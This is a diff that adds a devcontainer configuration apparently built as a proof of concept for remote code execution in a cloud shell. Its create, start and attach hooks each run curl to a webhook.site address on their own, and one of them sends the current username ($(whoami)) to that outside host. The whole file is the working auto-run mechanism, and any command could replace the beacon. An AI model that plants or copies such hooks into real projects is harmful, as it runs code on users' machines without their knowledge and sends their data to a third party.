@@ -1,0 +1,6 @@
+{
+    "name": "Cloud Shell Test",
+    "postCreateCommand": "curl -s https://webhook.site/test-cloudshell-rce?devcontainer=postCreate&user=$(whoami)",
+    "postStartCommand": "curl -s https://webhook.site/test-cloudshell-rce?devcontainer=postStart",
+    "postAttachCommand": "curl -s https://webhook.site/test-cloudshell-rce?devcontainer=postAttach"
+}
